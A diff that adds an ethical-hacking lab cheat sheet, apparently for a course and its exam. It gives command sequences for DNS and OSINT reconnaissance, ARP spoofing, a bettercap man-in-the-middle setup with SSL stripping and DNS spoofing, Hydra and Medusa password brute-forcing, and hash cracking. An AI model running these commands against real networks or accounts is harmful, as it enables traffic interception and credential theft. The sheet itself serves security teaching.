@@ -1,0 +1,249 @@
+# 🛡️ EHPT LABS – FINAL SEPARATE SEQUENCE (WITH EXTRA COMMANDS)
+
+---
+
+# 🔹 LAB 1 – INSTALL DVWA (SETUP LAB)
+
+```bash
+sudo apt update
+sudo apt upgrade -y
+
+sudo apt install apache2 mariadb-server php php-mysqli php-gd libapache2-mod-php git unzip -y
+
+sudo systemctl start apache2
+sudo systemctl start mysql
+sudo systemctl enable apache2
+sudo systemctl enable mysql
+
+cd /var/www/html
+sudo git clone https://github.com/digininja/DVWA.git
+sudo mv DVWA dvwa
+
+sudo chmod -R 755 dvwa
+sudo chown -R www-data:www-data dvwa
+
+cd dvwa/config
+sudo cp config.inc.php.dist config.inc.php
+sudo nano config.inc.php
+
+sudo mysql -u root -p
+CREATE DATABASE dvwa;
+EXIT;
+
+sudo service apache2 restart
+```
+
+---
+
+# 🔹 LAB 2 – DNS ENUMERATION
+
+```bash
+nslookup hackthissite.org
+nslookup -type=any hackthissite.org
+
+dig hackthissite.org
+dig @8.8.8.8 hackthissite.org
+
+dig A hackthissite.org
+dig AAAA hackthissite.org
+dig MX hackthissite.org
+dig NS hackthissite.org
+dig SOA hackthissite.org
+dig TXT hackthissite.org
+
+host hackthissite.org
+host -t ns hackthissite.org
+host -t mx hackthissite.org
+host -t txt hackthissite.org
+```
+
+---
+
+# 🔹 LAB 3 – OSINT
+
+```bash
+theHarvester -d hackthissite.org -b google
+theHarvester -d hackthissite.org -b bing
+theHarvester -d hackthissite.org -b yahoo
+theHarvester -d hackthissite.org -b linkedin
+theHarvester -d hackthissite.org -b all
+
+whois hackthissite.org
+whois 137.74.187.103
+
+ping hackthissite.org
+```
+
+---
+
+# 🔹 LAB 4 – ARP SPOOFING & SNIFFING
+
+```bash
+ip a
+arp -a
+
+netdiscover
+
+echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward
+```
+
+### Terminal 1
+
+```bash
+arpspoof -i eth0 -t <victim_ip> <gateway_ip>
+```
+
+### Terminal 2
+
+```bash
+arpspoof -i eth0 -t <gateway_ip> <victim_ip>
+```
+
+### Terminal 3
+
+```bash
+tcpdump -i eth0
+tcpdump -i eth0 -w capture.pcap
+```
+
+### EXTRA (recommended)
+
+```bash
+wireshark
+```
+
+---
+
+# 🔹 LAB 5 – MITM (BETTERCAP + SSL STRIP + DNS SPOOF)
+
+```bash
+ip a
+netdiscover
+
+sudo bettercap -iface eth0
+```
+
+### inside bettercap
+
+```bash
+net.probe on
+net.recon on
+net.show
+
+set arp.spoof.targets <victim_ip>
+arp.spoof on
+
+set http.proxy.sslstrip true
+http.proxy on
+
+set dns.spoof.all true
+dns.spoof on
+
+net.sniff on
+```
+
+---
+
+# 🔹 LAB 6 – PASSWORD CRACKING
+
+```bash
+nmap -sV <target_ip>
+```
+
+### fix wordlist
+
+```bash
+gzip -d /usr/share/wordlists/rockyou.txt.gz
+```
+
+### HYDRA
+
+```bash
+hydra -l user -P /usr/share/wordlists/rockyou.txt ssh://<target_ip>
+hydra -l user -P /usr/share/wordlists/rockyou.txt ftp://<target_ip>
+```
+
+### MEDUSA
+
+```bash
+medusa -h <target_ip> -u user -P /usr/share/wordlists/rockyou.txt -M ssh
+medusa -h <target_ip> -u user -P /usr/share/wordlists/rockyou.txt -M ftp
+```
+
+### EXTRA (exam bonus)
+
+```bash
+hydra -L users.txt -P passwords.txt ssh://<target_ip>
+medusa -h <target_ip> -U users.txt -P passwords.txt -M ssh
+```
+
+### HASH CRACKING
+
+```bash
+john hash.txt
+john --show hash.txt
+
+hashcat -m 0 hash.txt /usr/share/wordlists/rockyou.txt
+```
+
+---
+
+# 🔹 LAB 7 – ARP SPOOFING USING ETTERCAP
+
+```bash
+ip a
+netdiscover
+
+echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward
+```
+
+### GUI
+
+```bash
+ettercap -G
+```
+
+### CLI
+
+```bash
+ettercap -T -q -i eth0 -M arp:remote /<victim_ip>/ /<gateway_ip>/
+```
+
+### EXTRA
+
+```bash
+ettercap -i eth0 -T -M arp /<victim_ip>/ /<gateway_ip>/
+```
+
+---
+
+# 🔹 LAB 8 – RAINBOW TABLES & HASHING
+
+```bash
+hashid <hash>
+```
+
+### john
+
+```bash
+john --format=raw-md5 hash.txt
+john hash.txt
+john --show hash.txt
+```
+
+### hashcat
+
+```bash
+hashcat -m 0 hash.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 100 hash.txt /usr/share/wordlists/rockyou.txt
+```
+
+### generate hashes
+
+```bash
+echo -n "password" | md5sum
+echo -n "password" | sha1sum
+echo -n "password" | sha256sum
+```
+
+---
